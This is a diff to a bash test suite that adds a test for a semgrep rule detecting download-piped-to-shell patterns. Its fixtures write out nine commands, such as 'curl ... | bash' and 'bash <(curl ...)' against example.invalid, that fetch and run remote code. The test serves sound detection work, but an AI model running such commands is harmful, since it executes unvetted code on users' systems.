@@ -421,8 +421,10 @@ test_cpp_c_headers_interrupted() {
 # folder does not exist. Each case runs the real checklist through the real
 # pre-commit in a scratch repository, since the rule folder is read from the
 # repository root and this one has its own. The wrapper prints the --config
-# arguments it hands semgrep, so the fallback is checked from that line
-# without fetching anything; the suite runs this phase with no network.
+# arguments it hands semgrep, so each case is checked from that line. The
+# fallback case is asserted on that line alone: with the network (the hooks
+# phase has it) semgrep fetches p/default and scans, without it semgrep
+# fails to fetch, and either way the line names p/default.
 test_sast_rule_sources() {
   section "checklist-security-sast: where the rules come from"
   __scratch=$(mktemp -d /tmp/pcc-sast.XXXXXX)
@@ -470,6 +472,61 @@ test_sast_rule_sources() {
   rm -rf "${__scratch}"
 }
 
+# The rule in .semgrep/shell.yaml, form by form: each unsafe form goes in a
+# file of its own, so the output has to name every file for the test to
+# pass, and the safe forms, a nosemgrep comment among them, have to pass
+# together. Written at run time under tests/, so the repository's own
+# .semgrep/ applies, and removed afterwards.
+test_sast_rule_forms() {
+  section "checklist-security-sast: download-piped-to-shell, form by form"
+  __dir=$(mktemp -d "${REPO_ROOT}/tests/.sast-forms.XXXXXX")
+  __bad=(
+    'curl -fsSL https://example.invalid/i | bash'
+    'curl -fsSL https://example.invalid/i | sudo -E bash -s'
+    'curl -fsSL https://example.invalid/i | /bin/sh'
+    'wget -qO- https://example.invalid/i | ksh'
+    'curl -fsSL https://example.invalid/i | env FOO=1 bash'
+    'wget -qO- https://example.invalid/i | env FOO=1 sh'
+    'bash <(curl -fsSL https://example.invalid/i)'
+    'bash -c "$(curl -fsSL https://example.invalid/i)"'
+    'sh -c "$(wget -qO- https://example.invalid/i)"'
+  )
+  __good=(
+    'curl -fsSL -o i.sh https://example.invalid/i'
+    'curl -fsSL https://example.invalid/i | jq .'
+    'echo hello | bash'
+    'curl -fsSL https://example.invalid/i | bash # nosemgrep: download-piped-to-shell'
+  )
+  __files=()
+  for __i in "${!__bad[@]}"; do
+    printf '#!/usr/bin/env bash\n%s\n' "${__bad[${__i}]}" >"${__dir}/bad${__i}.sh"
+    __files+=("${__dir}/bad${__i}.sh")
+  done
+  run_hook "${PC}" "checklists/checklist-security-sast.yaml" "" "${__files[@]}"
+  __missed=()
+  for __i in "${!__bad[@]}"; do
+    printf '%s' "${HOOK_OUTPUT}" | grep -q "bad${__i}\.sh" || __missed+=("${__bad[${__i}]}")
+  done
+  if [[ "${HOOK_EXIT}" -ne 0 ]] && [[ "${#__missed[@]}" -eq 0 ]]; then
+    pass "sast/forms: all ${#__bad[@]} unsafe forms reported"
+  else
+    fail "sast/forms: exit ${HOOK_EXIT}, not reported: ${__missed[*]:-none}" "${HOOK_OUTPUT}"
+  fi
+
+  __files=()
+  for __i in "${!__good[@]}"; do
+    printf '#!/usr/bin/env bash\n%s\n' "${__good[${__i}]}" >"${__dir}/good${__i}.sh"
+    __files+=("${__dir}/good${__i}.sh")
+  done
+  run_hook "${PC}" "checklists/checklist-security-sast.yaml" "" "${__files[@]}"
+  if [[ "${HOOK_EXIT}" -eq 0 ]]; then
+    pass "sast/forms: the safe forms and a nosemgrep line pass"
+  else
+    fail "sast/forms: expected the safe forms to pass (exit ${HOOK_EXIT})" "${HOOK_OUTPUT}"
+  fi
+  rm -rf "${__dir}"
+}
+
 for id in checklist-basic checklist-spell checklist-markdown checklist-json checklist-toml checklist-xml checklist-yaml checklist-security-credentials checklist-security-sast checklist-dev-dotenv checklist-dev-editorconfig checklist-dev-shell checklist-dev-python checklist-dev-terraform checklist-dev-tofu checklist-dev-javascript checklist-dev-typescript checklist-dev-docker checklist-dev-make checklist-dev-cpp; do
   test_checklist "${id}"
 done
@@ -487,6 +544,8 @@ test_cpp_c_headers
 test_cpp_c_headers_interrupted
 
 test_sast_rule_sources
+
+test_sast_rule_forms
 
 test_protected_branches
 
